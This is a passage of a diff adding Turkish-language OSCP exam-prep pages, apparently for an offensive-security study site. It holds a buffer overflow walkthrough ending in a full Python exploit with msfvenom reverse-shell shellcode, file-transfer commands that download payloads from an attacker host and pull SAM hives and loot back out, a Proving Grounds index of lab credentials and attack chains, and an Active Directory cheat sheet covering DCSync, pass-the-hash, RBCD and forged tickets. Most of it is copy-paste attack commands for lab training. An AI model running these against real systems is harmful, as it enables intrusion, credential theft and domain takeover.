+        print("Crashed at ~%d bytes" % len(buffer)); sys.exit(0)
+```
+Alternatif: `generic_send_tcp` / spike veya boofuzz.
+
+## Adim 2 — Offset (pattern_create + pattern_offset)
+Cokme yaklasik 2000'de oldu diyelim; 2400'luk desen gonder.
+```bash
+/usr/share/metasploit-framework/tools/exploit/pattern_create.rb -l 2400
+```
+Bu deseni payload'a koyup gonder, Immunity'de EIP degerini oku (orn 39694438), sonra:
+```bash
+/usr/share/metasploit-framework/tools/exploit/pattern_offset.rb -l 2400 -q 39694438
+# Ciktidaki "Exact match at offset N" -> offset = N
+```
+
+## Adim 3 — EIP kontrol (offset + BBBB)
+Offset'i dogrula: o kadar A, sonra 4 B; EIP tam 42424242 (BBBB) olmali.
+```python
+offset = 1978   # pattern_offset ciktisi
+buffer = b"A"*offset + b"B"*4 + b"C"*500
+s.send(b"OVERFLOW1 " + buffer + b"\r\n")
+```
+Immunity'de EIP = 42424242 ise EIP'yi kontrol ediyorsun demektir.
+
+## Adim 4 — Badchars (kotu karakterler)
+\x00'dan \xff'e tum byte'lari gonder, hangileri bozuluyor/kaybolan bul.
+```python
+badchars = (
+b"\x01\x02\x03\x04\x05\x06\x07\x08\x09\x0a\x0b\x0c\x0d\x0e\x0f\x10"
+b"\x11\x12\x13\x14\x15\x16\x17\x18\x19\x1a\x1b\x1c\x1d\x1e\x1f\x20"
+b"\x21\x22\x23\x24\x25\x26\x27\x28\x29\x2a\x2b\x2c\x2d\x2e\x2f\x30"
+b"\x31\x32\x33\x34\x35\x36\x37\x38\x39\x3a\x3b\x3c\x3d\x3e\x3f\x40"
+b"\x41\x42\x43\x44\x45\x46\x47\x48\x49\x4a\x4b\x4c\x4d\x4e\x4f\x50"
+b"\x51\x52\x53\x54\x55\x56\x57\x58\x59\x5a\x5b\x5c\x5d\x5e\x5f\x60"
+b"\x61\x62\x63\x64\x65\x66\x67\x68\x69\x6a\x6b\x6c\x6d\x6e\x6f\x70"
+b"\x71\x72\x73\x74\x75\x76\x77\x78\x79\x7a\x7b\x7c\x7d\x7e\x7f\x80"
+b"\x81\x82\x83\x84\x85\x86\x87\x88\x89\x8a\x8b\x8c\x8d\x8e\x8f\x90"
+b"\x91\x92\x93\x94\x95\x96\x97\x98\x99\x9a\x9b\x9c\x9d\x9e\x9f\xa0"
+b"\xa1\xa2\xa3\xa4\xa5\xa6\xa7\xa8\xa9\xaa\xab\xac\xad\xae\xaf\xb0"
+b"\xb1\xb2\xb3\xb4\xb5\xb6\xb7\xb8\xb9\xba\xbb\xbc\xbd\xbe\xbf\xc0"
+b"\xc1\xc2\xc3\xc4\xc5\xc6\xc7\xc8\xc9\xca\xcb\xcc\xcd\xce\xcf\xd0"
+b"\xd1\xd2\xd3\xd4\xd5\xd6\xd7\xd8\xd9\xda\xdb\xdc\xdd\xde\xdf\xe0"
+b"\xe1\xe2\xe3\xe4\xe5\xe6\xe7\xe8\xe9\xea\xeb\xec\xed\xee\xef\xf0"
+b"\xf1\xf2\xf3\xf4\xf5\xf6\xf7\xf8\xf9\xfa\xfb\xfc\xfd\xfe\xff")
+buffer = b"A"*offset + b"B"*4 + badchars
+```
+\x00 her zaman bad. ESP'ye git, mona ile karsilastir:
+```text
+!mona bytearray -b "\x00"
+!mona compare -f C:\mona\bytearray.bin -a <ESP_adresi>
+```
+Bozulan byte'lari -b listesine ekle, mona bytearray'i guncelle, tekrar dene.
+
+## Adim 5 — JMP ESP adresi bul (mona)
+ASLR/rebase olmayan, badchar icermeyen bir modulden JMP ESP bul.
+```text
+!mona modules
+!mona jmp -r esp -m slmfc.dll
+```
+Donen adresi (orn 0x5f4a358f) little-endian yaz: `\x8f\x35\x4a\x5f`.
+```python
+eip = b"\x8f\x35\x4a\x5f"   # 0x5f4a358f JMP ESP (little-endian)
+```
+
+## Adim 6 — Shellcode uret (msfvenom) + tam exploit
+Bulunan badchars'i -b ile disla, encoder kullan.
+```bash
+msfvenom -p windows/shell_reverse_tcp LHOST=KALI LPORT=4444 EXITFUNC=thread -b "\x00\x0a\x0d" -e x86/shikata_ga_nai -f c
+```
+Kali dinleyici:
+```bash
+nc -lvnp 4444
+```
+Tam exploit iskeleti (NOP sled + shellcode):
+```python
+#!/usr/bin/env python3
+import socket
+ip = "HEDEF"; port = 9999
+offset = 1978
+eip = b"\x8f\x35\x4a\x5f"          # JMP ESP (little-endian)
+nops = b"\x90" * 16               # NOP sled
+overflow = (b"\xdb...")            # msfvenom -f python ciktisini buraya
+buffer = b"A"*offset + eip + nops + overflow
+s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+s.connect((ip, port))
+s.send(b"OVERFLOW1 " + buffer + b"\r\n")
+s.close()
+```
+
+## Kyoto kutusu ornegi (komut prefix'li servis)
+Kyoto/SLMail tarzi: servis bir komut bekler. Prefix'i ekle, geri kalan ayni akis.
+```python
+prefix = b"OVERFLOW1 "           # Kyoto icin; SLMail'de b"" + ozel format
+buffer = prefix + b"A"*offset + eip + nops + overflow + b"\r\n"
+```
+SLMail (POP3) ozel: payload `PASS ` komutundan sonra gonderilir, offset ~2606, JMP ESP `SLMFC.dll` icinden.
+```python
+# SLMail iskelet
+s.recv(1024)
+s.send(b"USER test\r\n"); s.recv(1024)
+s.send(b"PASS " + buffer + b"\r\n")
+```
+> win: exploit.py calisinca nc dinleyicisinde shell dustu, `whoami` SYSTEM/Administrator donduyse BOF tamamdir; immediate priv esc.
+</script>
+
+<script type="text/markdown" data-id="help-transfer-x" data-group="helper" data-title="Dosya Transferi — İleri (curl.exe, smbserver, evil-winrm)" data-difficulty="Ref" data-tags="curl.exe, wget.exe, smbserver, impacket, evil-winrm upload, download, scp, base64, copy, smb2support, modern windows" data-summary="Modern Windows ve AD icin ileri transfer: curl.exe, impacket-smbserver, evil-winrm up/down, base64.">
+## Hangisi ne zaman
+- HTTP cikis acik + modern Windows -> **curl.exe** (Win10 1803+ / Server 2019+ hazir gelir).
+- SMB acik (445) + ayni LAN -> **impacket-smbserver** (en hizli, klasor mount gibi).
+- Zaten WinRM/evil-winrm shell'in var -> **upload/download** komutlari.
+- Hicbiri yoksa, sadece shell varsa -> **base64 kopyala-yapistir**.
+- Linux pivot/SSH varsa -> **scp**.
+
+> tip: Once `python3 -m http.server 80` ile Kali'de servis ac; cogu transfer bunun uzerinden gider.
+
+## Adim 1 — Modern Windows: curl.exe ve wget.exe
+curl.exe gercek bir binary'dir (PowerShell alias'i degil), .exe uzantisini acikca yaz.
+```cmd
+curl.exe http://KALI/sh.exe -o C:\Windows\Temp\sh.exe
+curl.exe -k https://KALI/sh.exe -o C:\Windows\Temp\sh.exe
+```
+PowerShell esdegerleri (curl yoksa):
+```powershell
+Invoke-WebRequest http://KALI/sh.exe -OutFile C:\Windows\Temp\sh.exe -UseBasicParsing
+(New-Object Net.WebClient).DownloadFile('http://KALI/sh.exe','C:\Windows\Temp\sh.exe')
+wget.exe http://KALI/sh.exe -O C:\Windows\Temp\sh.exe
+```
+Kali servis:
+```bash
+python3 -m http.server 80
+```
+
+## Adim 2 — impacket-smbserver (en pratik)
+Modern Windows guest erisimini kapatir; SMBv2 + kullanici/parola ile auth'lu share ac.
+```bash
+# Kali (auth'lu, modern Windows icin onerilen)
+impacket-smbserver share $(pwd) -smb2support -user test -password test
+# ya da basit (eski hedefler):
+impacket-smbserver share . -smb2support
+```
+Hedefte mount + kopyalama (her iki yon):
+```cmd
+net use \\KALI\share /user:test test
+copy \\KALI\share\sh.exe C:\Windows\Temp\sh.exe
+copy C:\Users\KULLANICI\Desktop\loot.zip \\KALI\share\loot.zip
+dir \\KALI\share
+```
+Direkt path ile calistirma (kopyalamadan):
+```cmd
+\\KALI\share\sh.exe
+```
+
+## Adim 3 — evil-winrm icinde upload / download
+WinRM (5985) acik + kimlik bilgisi varsa.
+```bash
+evil-winrm -i HEDEF -u KULLANICI -p 'PAROLA'
+# pass-the-hash ile:
+evil-winrm -i HEDEF -u KULLANICI -H <NTLM_HASH>
+```
+Shell icinde:
+```text
+upload /home/kali/sh.exe C:\Windows\Temp\sh.exe
+download C:\Users\KULLANICI\Desktop\flag.txt /home/kali/flag.txt
+```
+> note: evil-winrm `-s` ile script klasoru, `-e` ile exe klasoru mount edip `Bypass-4MSI` ve `Invoke-Binary` kullanabilirsin.
+
+## Adim 4 — base64 kopyala-yapistir (sadece shell varken)
+Ag transferi yoksa; kucuk dosyalar icin ideal.
+```bash
+# Kali: tek satira encode et
+base64 -w0 sh.exe > sh.b64
+cat sh.b64
+```
+Hedefte (PowerShell ile decode + yaz):
+```powershell
+$b64 = "<YAPISTIR_BASE64>"
+[IO.File]::WriteAllBytes("C:\Windows\Temp\sh.exe", [Convert]::FromBase64String($b64))
+```
+Ters yon (hedeften Kali'ye, dosyayi base64'le ekrana bas):
+```powershell
+[Convert]::ToBase64String([IO.File]::ReadAllBytes("C:\loot\sam"))
+```
+Kali'de geri cevir:
+```bash
+echo "<YAPISTIR>" | base64 -d > sam
+```
+
+## Adim 5 — scp (OpenSSH)
+Hedefte OpenSSH client (modern Windows'ta var) ya da Linux pivot.
+```bash
+# Kali'den hedefe
+scp sh.exe KULLANICI@HEDEF:C:\\Windows\\Temp\\sh.exe
+# Hedeften Kali'ye
+scp KULLANICI@HEDEF:C:\\Users\\KULLANICI\\flag.txt .
+```
+
+## Adim 6 — FTP / TFTP (scripted, non-interactive)
+GUI/etkilesim yoksa script dosyasiyla.
+```bash
+# Kali FTP sunucu
+python3 -m pyftpdlib -p 21 -w
+```
+Hedefte FTP script (etkilesimsiz):
+```cmd
+echo open KALI 21> ftp.txt & echo anonymous>> ftp.txt & echo pass>> ftp.txt & echo binary>> ftp.txt & echo get sh.exe>> ftp.txt & echo bye>> ftp.txt & ftp -n -s:ftp.txt
+```
+TFTP (eski Windows, UDP 69):
+```bash
+# Kali
+atftpd --daemon --port 69 /tftp
+```
+```cmd
+tftp -i KALI GET sh.exe
+```
+
+## Adim 7 — WebDAV (kisaca)
+SMB bloklu ama HTTP acikken; SMB-benzeri UNC erisimi verir.
+```bash
+# Kali: wsgidav ile WebDAV share
+wsgidav --host=0.0.0.0 --port=80 --root=/home/kali/share --auth=anonymous
+```
+Hedefte:
+```cmd
+copy \\KALI@80\share\sh.exe C:\Windows\Temp\sh.exe
+dir \\KALI@80\DavWWWRoot
+```
+> win: dosya hedefe gecip `C:\Windows\Temp\sh.exe` calistiginda reverse shell/loot transferi tamam; transfer asamasini gectin.
+</script>
+
+<script type="text/markdown" data-id="cheat-pg-index" data-group="cheat" data-title="PG Windows & AD Pratik Kutuları → Teknik İndeksi" data-difficulty="Ref" data-tags="proving grounds, pg practice, tjnull, index, box, writeup, algernon, jacko, kevin, resourced, hutch, squid, dvr4, shenzi, nickel, slort, medjed" data-summary="tjnull PG listesindeki Windows/AD kutuları: her biri hangi foothold + privesc tekniğini öğretir.">
+> info: Bunlar **OSCP pratik LAB** kutularıdır (Offsec Proving Grounds, tjnull listesi). **Gerçek sınav bu kutuların aynısı değildir** — amaç bir tekniği **tanımak**: foothold kalıbı + privesc kalıbı. Sınavda bir port/yazılım/registry anahtarı gördüğünde "bu hangi kutuya benziyor?" diye düşün ve ilgili site bölümüne git. Burada tekrar tekrar çıkan teknikler: AlwaysInstallElevated (MSI), yazılabilir servis binary, SeImpersonate (Potato), kernel exploit, LAPS/RBCD/Kerberoast (AD).
+
+> warn: Birebir exploit hatırlamana gerek yok; **kalıbı** hatırla. Aşağıdaki "Site bölümü" sütunu, o kutudaki tekniğin bu sitedeki hangi senaryoda anlatıldığını gösterir — sınavda oraya git, komutları oradan kopyala.
+
+## Tablo 1 — PG Practice (Windows lokal yetki yükseltme)
+
+| Kutu | Foothold | PrivEsc | Site bölümü |
+|---|---|---|---|
+| **Algernon** | SmarterMail Build 6985 (port 9998/17001), .NET remoting deserialization (CVE-2019-7214, EDB 49216): `49216.py` içinde HOST/PORT=17001/LHOST/LPORT düzenle + `nc -lvnp` | Yok — shell direkt **SYSTEM** | Foothold → Servis/Yazılım Açıkları |
+| **Authby** | FTP (port 21) anonymous + `offsec:elite`; yazılabilir FTP dizini web root'a maplenmiş; `simple-backdoor.php` yükle, sonra `msfvenom -p windows/shell_reverse_tcp -f exe` ile `shell.exe` çalıştır | Kernel exploit **MS11-046** (WS2008 SP1 x86 AFD) → SYSTEM | Senaryo: Kernel Exploit |
+| **Craft** | Web `.odt` upload (port 80); LibreOffice Basic makrosu (Shell → PowerShell reverse shell), sunucu dosyayı açınca tetiklenir | **AlwaysInstallElevated** (HKLM+HKCU): `msfvenom -f msi` + `msiexec /quiet /qn /i evil.msi` → SYSTEM | Senaryo: AlwaysInstallElevated |
+| **Hutch** | AD + IIS WebDAV (port 80); LDAP anonymous, parola user `description` alanında; `curl -T shell.aspx ... -u fmcsorley:<pass>` ile ASPX yükle | **LAPS** okuma hakkı: `ldapsearch ... ms-MCS-AdmPwd` → local Administrator parolası → `psexec.py`/`evil-winrm` | AD: Enum + LAPS / Lateral |
+| **Internal** | SMB (port 445) **EternalBlue MS17-010** (WS2008): `exploit/windows/smb/ms17_010_eternalblue` | Yok — direkt **SYSTEM** | Senaryo: Kernel Exploit / SMB |
+| **Jacko** | H2 Database Console (port 8082) v1.4.199, `sa` + boş parola; `JNIScriptEngine` ile SQL üzerinden OS komutu → reverse shell | **PaperStream IP TWAIN** (CVE-2018-16156, EDB 49382): kötü `UninOldIS.dll` (msfvenom) + `49382.ps1` → `FJTWSVIC` servisi DLL yükler → SYSTEM | Senaryo: DLL Hijacking |
+| **Kevin** | HP Power Manager 4.2 (port 80), `admin:admin`; `formExportDataLogs` BOF (EDB 10099, CVE-2009-2685); shellcode'u `msfvenom ... -b "\x00\x3a\x26..." -f py` ile değiştir | Yok — servis **SYSTEM** çalışıyor, BOF shell direkt SYSTEM | Yardımcı: Buffer Overflow |
+| **Squid** | Squid proxy (port 3128); `spose.py` ile iç port tara → port 8080 WAMP/MySQL (FoxyProxy); MySQL root/boş + `SELECT '<?php ...' INTO OUTFILE 'C:/wamp/www/shell.php'` | İlk shell zaten admin seviyesinde (certutil ile nc.exe) — ayrı escalation yok | Foothold: Web (SQLi → webshell) |
+| **DVR4** | Argus Surveillance DVR 4.0 (port 8080) **CVE-2022-25012** path traversal (`WEBACCOUNT.CGI` RESULTPAGE `../`); `DVRParams.ini` oku → parolayı çöz (`14WatchD0g$`); ayrıca `id_rsa` oku → SSH (Viewer) | `runas /user:Administrator "nc.exe -e cmd.exe <KALI> 445"` ile cracked parola → SYSTEM | Senaryo: Kayıtlı/Cracked Creds → runas |
+| **Hepet** | Team sayfasındaki bio (`SicMundusCreatusEst`) = IMAP parolası; mail sunucusu `.ods` otomatik açıyor; VBA makro (255-char limiti aş) → powercat reverse shell; `sendemail` ile gönder → ela_arwel | **VeyonService** LocalSystem ama user-writable dizinde: binary'yi msfvenom payload ile değiştir, **reboot** → SYSTEM | Senaryo: Zayıf Servis Binary İzinleri |
+| **Shenzi** | `smbclient -N -L` → unauth "Shenzi" share → `passwords.txt` (`admin:FeltHeadwallWight357`); WordPress `/Shenzi` `/wp-admin`; plugin ZIP veya `header.php` ile reverse shell | **AlwaysInstallElevated** (PowerUp `Invoke-AllChecks`): `msfvenom -f msi` + `msiexec /quiet /qn /i rev.msi` → SYSTEM | Senaryo: AlwaysInstallElevated |
+| **Nickel** | Port 8089 DevOps dashboard → iç port 33333 (POST + `Content-Length`) → base64 SSH creds (`ariah`); decode + SSH | `C:\ftp\Infrastructure.pdf` → `pdfcrack -w rockyou.txt` (`ariah4168`); PDF içindeki geçici SYSTEM HTTP endpoint'i `Invoke-WebRequest` ile çağır → ariah'yı Administrators'a ekle | Foothold: Creds avı / Enum |
+| **Slort** | XAMPP web app (port 4443/8080) `/site`; `page` parametresi LFI **ve** RFI; iki PHP dosya host et (biri certutil ile payload indirir, diğeri çalıştırır) | `C:\backup\info.txt` → `tftp.exe` her 5 dk SYSTEM scheduled task; binary'yi msfvenom payload ile değiştir → SYSTEM | Senaryo: Scheduled Task |
+| **MedJed** | Web app (port 33033) "Request Profile SLUG" **SQLi**; `' UNION SELECT (...) INTO OUTFILE 'C:/xampp/htdocs/cmd.php' -- -` ile webshell (port 45332); certutil + msfvenom reverse shell | **BarracudaDriver v6.5** auto-start: `bd.service.exe`'yi yedekle, `bd.exe`'yi msfvenom payload ile değiştir, `shutdown -r` → SYSTEM | Senaryo: Zayıf Servis Binary / Foothold SQLi |
+| **Monster** | Monstra CMS 3.0.4 (`/blog`, port 80); CeWL wordlist + Burp Intruder → `admin:wazowski`; EDB 52038 authenticated webshell (`python3 52038.py ... admin wazowski`) → mike | **XAMPP Control Panel** (searchsploit 50337): `xampp-control.ini`'deki editör yolunu msfvenom payload ile değiştir → SYSTEM | Senaryo: Zayıf Servis/Config |
+| **Mice** | RemoteMouse 3.008 (port 1978) unauth RCE; `RemoteMouse-3.008-Exploit.py --target-ip <HEDEF> --cmd "..."` (önce nc.exe yükle) | `recentservers.xml` base64 parola (`ControlFreak11`) → RDP (divine); RemoteMouse Settings > Change → `cmd.exe` yolu → SYSTEM | Senaryo: GUI/Servis kötüye kullanma |
+| **Sams** | Schlix CMS (port 80/443); `/testing/install` → kendi MySQL'ine bağla → admin panel; `/admin/app/core.blockmanager` ZIP upload veya nc.exe ile reverse shell | PSReadline geçmişi → `config.inc.old.php` → MySQL root creds → parola reuse Administrator; `PsExec64.exe -i -s \\localhost cmd.exe` → SYSTEM | Senaryo: Kayıtlı Creds / PSReadline |
+| **Osaka** | Custom "Simple FTP Server" (`ftp.exe`, port 21) anonymous; DEBUG'da **format string** + RETR'de **stack BOF** (DEP açık); `DEBUG %x|%x` ile ASLR aş, `VirtualAlloc` ROP zinciri ile DEP bypass | Landing shell'de **SeDebugPrivilege**; `psgetsys.ps1` (`CreateProcessFromParent`) ile winlogon.exe'den process spawn → RDP | Senaryo: SeDebugPrivilege / BOF |
+| **Symbolic** | HTML→PDF converter (port 80, PHP/XAMPP) **SSRF**; PHP `header()` ile lokal dosya oku → `C:\Users\p4yl0ad\.ssh\id_rsa` → SSH | Scheduled `backup.ps1` `request.log`'u kopyalıyor; `CreateSymlink.exe` ile junction → Administrator `id_rsa`'yı yedeğe çek → SSH | Senaryo: Symlink/Junction abuse |
+| **Kyoto (BOF)** | Custom "SimpleFTP" (`ftp.exe`, port 21) `admin:SafariDozeDust17`; **PASS** komutu stack BOF, EIP offset **270**, badchars `\x00\x0a\x0d\x25\x26\x2b\x3d`; JMP ESP `0x004016be` veya `0x10090c83` (libspp.dll); `msfvenom ... -e x86/shikata_ga_nai` | "KYOTOSOFTGPO Admins" → GPO yazma; `SharpGPOAbuse.exe --AddLocalAdmin`/`--AddTask` + `gpupdate /force` → SYSTEM | Yardımcı: Buffer Overflow / AD: GPO Abuse |
+
+## Tablo 2 — PG Practice (Active Directory → Domain Admin)
+
+| Kutu | İlk creds | DA yolu | Site bölümü |
+|---|---|---|---|
+| **Access** | `.htaccess` ile `.tty`→PHP RCE (svc_apache); Kerberoast `MSSQLSvc/DC.access.offsec` → `svc_mssql:trustno1` | `svc_mssql` **SeManageVolumePrivilege**: `SeManageVolumeExploit.exe` → `System32\wbem\`'e kötü DLL → SYSTEM | AD: Kerberoast → Senaryo: Privilege abuse |
+| **Heist** | SSRF (port 8080) → sunucuyu `responder -I tun0` ile auth ettir → `enox` NTLMv2 → `enox:california` | `enox` "Web Admins" **ReadGMSAPassword** (`svc_apache$`); `GMSAPasswordReader.exe` → PtH; **SeRestorePrivilege** → `utilman.exe` swap → RDP Win+U → SYSTEM | AD: gMSA / Senaryo: SeRestore |
+| **Vault** | Null SMB → yazılabilir `DocumentsShare`; `ntlm_theft.py` `.lnk` + `impacket-smbserver` → `ANIRUDH` NTLMv2 → `anirudh:SecureHM` | (1) **SeRestorePrivilege** → utilman swap → SYSTEM **veya** (2) BloodHound `GenericWrite` "Default Domain Policy" → `SharpGPOAbuse` → DA | AD: NTLM theft / ACL / GPO |
+| **Nagoya** | Spray `Craig.Carr:Spring2023`; SYSVOL `resetpassword.exe` (dnSpy, `strings -e l`) → `svc_helpdesk:...`; Kerberoast → `svc_mssql:Service1` | `rpcclient setuserinfo` ile `christopher.lewis` reset; **silver ticket** (`impacket-ticketer`) + chisel + `impacket-mssqlclient` → xp_cmdshell → **SeImpersonate** → `PrintSpoofer64.exe` → SYSTEM | AD: Tickets / Senaryo: SeImpersonate |
+| **Hokkaido** | `kerbrute userenum`; spray `info:info`; NETLOGON `password_reset.txt` → `discovery:Start123!`; MSSQL `sysauth` → `hrapp-service:Untimed$Runny` | `hrapp-service` **GenericWrite** → `targetedKerberoast.py` → `Hazel.Green:haze1988`; `rpcclient setuserinfo2` → `MOLLY.SMITH`; RDP **SeBackupPrivilege** → `reg save` SAM/SYSTEM → `secretsdump` → DA | AD: ACL Abuse / Senaryo: SeBackup |
+| **Resourced** | SMB `netexec --users` → `V.Ventz:HotelCalifornia194`; "Password Audit" share → ntds.dit/SYSTEM/SECURITY → `secretsdump` offline → `L.Livingstone` (PtH) | `GenericAll` over `RESOURCEDC$` → **RBCD**: `addcomputer` + `rbcd` + `getST -impersonate Administrator` → `KRB5CCNAME=... psexec -k -no-pass` → SYSTEM | AD: RBCD / Lateral |
+| **Hutch** | Anonymous LDAP → `fmcsorley` `description` = `CrabSharkJellyfish192`; WebDAV `curl -T shell.aspx` → IIS app pool | Authenticated LDAP `ms-MCS-AdmPwd` (**LAPS**) → local Administrator → `psexec.py` → SYSTEM | AD: Enum + LAPS |
+| **Nara** | World-writable `nara` share → `.lnk` + Responder → `TRACY.WHITE` NTLMv2 → `zqwj041FGX` | `GenericAll` "Remote Access" → `net rpc group addmem`; DPAPI `automation.txt` → `Jodie.Summers`; `certipy-ad find` **ESC1** (`NaraUser`) → `req -upn administrator` → `auth` → Administrator hash → DA | AD: ACL / Certipy (ADCS ESC1) |
+
+> tip: Sınavda tanıdık bir kalıp görürsen: **AlwaysInstallElevated** → "Senaryo: AlwaysInstallElevated"; **yazılabilir servis exe / scheduled task** → ilgili Senaryo; **SeImpersonate / SeBackup / SeRestore / SeDebug** → "Privilege Haritası"; **Kerberoast / AS-REP / RBCD / LAPS / Certipy ESC1** → AD bölümü. Önce buradan kalıbı bul, sonra o bölümden komutu kopyala.
+
+> note: Bu liste teknik **tanıma** içindir; her kutunun birebir adımları için orijinal writeup'a bak (tjnull / 0xdf / resmi PG yazıları). Emin olmadığın bir adımda "writeup'a bak" ve en olası tekniği uygula.
+</script>
+
+<script type="text/markdown" data-id="cheat-ad-oneliners" data-group="cheat" data-title="AD Tek-Satır Cheat Sheet" data-difficulty="Ref" data-tags="cheat sheet, ad, impacket, crackmapexec, netexec, evil-winrm, secretsdump, getnpusers, getuserspns, rbcd, getst, bloodhound, one-liner" data-summary="En sık kullanılan AD saldırı tek-satırları bir arada — kopyala-yapıştır.">
+> info: Hepsi **kopyala-yapıştır** içindir. Placeholder'ları değiştir: **HEDEF** = hedef IP, **DC** = domain controller IP, **KALI** = kendi IP'in, **DOMAIN** = `domain.local`, **U** = kullanıcı, **P** = parola, **HASH** = NTLM hash. Sıra: önce enum → user listesi → roasting/spray → BloodHound → dump → lateral → privesc (RBCD/ticket).
+
+> tip: `crackmapexec` (cme) artık `netexec` (nxc) — komutlar birebir aynı, sadece isim değişir. İkisinden hangisi kuruluysa onu kullan. `impacket-` öneki dağıtıma göre `impacket-getnpusers` veya `GetNPUsers.py` olabilir.
+
+## 1) Enumeration (creds yokken / azken)
+
+```bash
+# SMB temel + null/guest session
+crackmapexec smb HEDEF
+crackmapexec smb HEDEF -u '' -p '' --shares
+crackmapexec smb HEDEF -u 'guest' -p '' --shares
+nxc smb HEDEF -u U -p P --shares
+
+# RID brute (kullanıcı listesi çıkar) + parola politikası
+crackmapexec smb HEDEF -u U -p P --rid-brute
+crackmapexec smb HEDEF -u U -p P --pass-pol
+
+# enum4linux-ng (her şeyi topla)
+enum4linux-ng -A HEDEF
+
+# RPC null session
+rpcclient -U '' -N HEDEF
+# rpcclient içinde: enumdomusers ; querydispinfo ; enumdomgroups
+
+# LDAP anonymous bind (parola description alanında olabilir!)
+ldapsearch -x -H ldap://HEDEF -b "dc=DOMAIN,dc=local" "(objectClass=person)" | grep -i descr
+ldapsearch -x -H ldap://HEDEF -s base namingcontexts
+
+# SMB share içeriği
+smbclient -L //HEDEF/ -N
+smbmap -H HEDEF -u U -p P
+```
+
+## 2) Kullanıcı listesi çıkarma
+
+```bash
+# Kerberos pre-auth ile user enum (creds gerekmez)
+kerbrute userenum -d DOMAIN --dc DC /usr/share/seclists/Usernames/xato-net-10-million-usernames.txt
+
+# Kimlikli user dump
+impacket-GetADUsers -all DOMAIN/U:P -dc-ip DC
+crackmapexec ldap DC -u U -p P --users
+```
+
+## 3) Roasting (AS-REP + Kerberoast)
+
+```bash
+# AS-REP Roast (pre-auth kapalı kullanıcılar) — userlist ile
+impacket-GetNPUsers DOMAIN/ -usersfile users.txt -no-pass -dc-ip DC -format hashcat -outputfile asrep.hash
+# Kimlikliysen tüm domaini tara:
+impacket-GetNPUsers DOMAIN/U:P -request -dc-ip DC -format hashcat
+
+# Kerberoast (SPN'li service hesapları) — KİMLİK GEREKİR
+impacket-GetUserSPNs DOMAIN/U:P -dc-ip DC -request -outputfile kerb.hash
+crackmapexec ldap DC -u U -p P --kerberoasting kerb.hash
+
+# Kırma
+hashcat -m 18200 asrep.hash /usr/share/wordlists/rockyou.txt   # AS-REP
+hashcat -m 13100 kerb.hash /usr/share/wordlists/rockyou.txt    # Kerberoast (TGS)
+```
+
+## 4) Password Spray
+
+```bash
+# Tek parolayı tüm kullanıcılara dene (lockout'a dikkat: --continue-on-success kullan, --pass-pol'a bak)
+crackmapexec smb DC -u users.txt -p 'Spring2024!' --continue-on-success
+nxc smb DC -u users.txt -p 'Welcome1' --continue-on-success
+
+# Kerbrute spray (daha sessiz, lockout sayacını tetiklemez genelde)
+kerbrute passwordspray -d DOMAIN --dc DC users.txt 'Summer2024!'
+
+# Geçerli creds doğrulama (+ '[+] ... (Pwn3d!)' = admin)
+crackmapexec smb HEDEF -u U -p P
+```
+
+## 5) BloodHound (saldırı yolu haritası)
+
+```bash
+# Python ingestor (Linux'tan, kimlikli)
+bloodhound-python -d DOMAIN -u U -p P -ns DC -c all --zip
+
+# nxc/cme ile LDAP üzerinden
+crackmapexec ldap DC -u U -p P --bloodhound -c all --dns-server DC
+
+# On-host (Windows) SharpHound
+# SharpHound.exe -c All --zipfilename loot.zip
+```
+
+## 6) Hash Dump / DCSync
+
+```bash
+# DCSync (Replication hakkı olan kullanıcı: Domain Admin / DCSync hakkı)
+impacket-secretsdump DOMAIN/U:P@DC -just-dc
+impacket-secretsdump DOMAIN/U:P@DC -just-dc-ntlm
+impacket-secretsdump -hashes :HASH DOMAIN/U@DC -just-dc
+
+# Lokal SAM/LSA (admin shell'den çıkardığın hive'lar offline)
+impacket-secretsdump -system SYSTEM -sam SAM LOCAL
+impacket-secretsdump -ntds ntds.dit -system SYSTEM LOCAL
+
+# Uzaktan lokal hash dump (admin creds)
+crackmapexec smb HEDEF -u U -p P --sam --lsa
+```
+
+## 7) Lateral Movement (PtH dahil)
+
+```bash
+# Parola ile
+impacket-psexec DOMAIN/U:P@HEDEF
+impacket-wmiexec DOMAIN/U:P@HEDEF
+impacket-smbexec DOMAIN/U:P@HEDEF
+evil-winrm -i HEDEF -u U -p P
+
+# Pass-the-Hash (parola yok, NTLM var)
+impacket-psexec -hashes :HASH DOMAIN/U@HEDEF
+impacket-wmiexec -hashes :HASH DOMAIN/U@HEDEF
+evil-winrm -i HEDEF -u U -H HASH
+crackmapexec smb HEDEF -u U -H HASH        # '(Pwn3d!)' = admin
+crackmapexec winrm HEDEF -u U -H HASH
+```
+
+## 8) RBCD (Resource-Based Constrained Delegation)
+
+```bash
+# 1) Sahte makine hesabı oluştur (MachineAccountQuota>0)
+impacket-addcomputer -computer-name 'ATTACK$' -computer-pass 'P@ssw0rd123' DOMAIN/U:P -dc-ip DC
+
+# 2) Hedef bilgisayara delegation yaz (GenericWrite/GenericAll gerekir)
+impacket-rbcd -delegate-from 'ATTACK$' -delegate-to 'TARGETDC$' -action write DOMAIN/U:P
+
+# 3) Administrator için CIFS service ticket forge et
+impacket-getST -spn cifs/targetdc.DOMAIN -impersonate Administrator -dc-ip DC 'DOMAIN/ATTACK$:P@ssw0rd123'
+
+# 4) Ticket'ı kullan → SYSTEM
+export KRB5CCNAME=Administrator@cifs_targetdc.DOMAIN@DOMAIN.ccache
+impacket-psexec -k -no-pass DOMAIN/Administrator@targetdc.DOMAIN
+```
+
+## 9) Tickets (Silver / Golden)
+
+```bash
+# Silver ticket (service hash + SPN biliniyorsa, DC'ye gitmeden o servise erişim)
+impacket-ticketer -nthash SERVICEHASH -domain-sid S-1-5-21-... -domain DOMAIN -spn MSSQLSvc/host.DOMAIN:1433 Administrator
+# Golden ticket (krbtgt hash → tüm domain)
+impacket-ticketer -nthash KRBTGTHASH -domain-sid S-1-5-21-... -domain DOMAIN Administrator
+export KRB5CCNAME=Administrator.ccache
+impacket-psexec -k -no-pass DOMAIN/Administrator@host.DOMAIN
+```
+
+## 10) MSSQL (Windows auth + xp_cmdshell)
+
+```bash
+impacket-mssqlclient DOMAIN/U:P@HEDEF -windows-auth
+impacket-mssqlclient -hashes :HASH DOMAIN/U@HEDEF -windows-auth
+# Bağlandıktan sonra (SQL prompt içinde):
+#   enable_xp_cmdshell
+#   xp_cmdshell whoami
+#   xp_cmdshell powershell -e <b64 reverse shell>
+```
+
+## 11) ADCS / Certipy (ESC1 — hızlı hatırlatma)
+
+```bash
+# Zayıf template bul
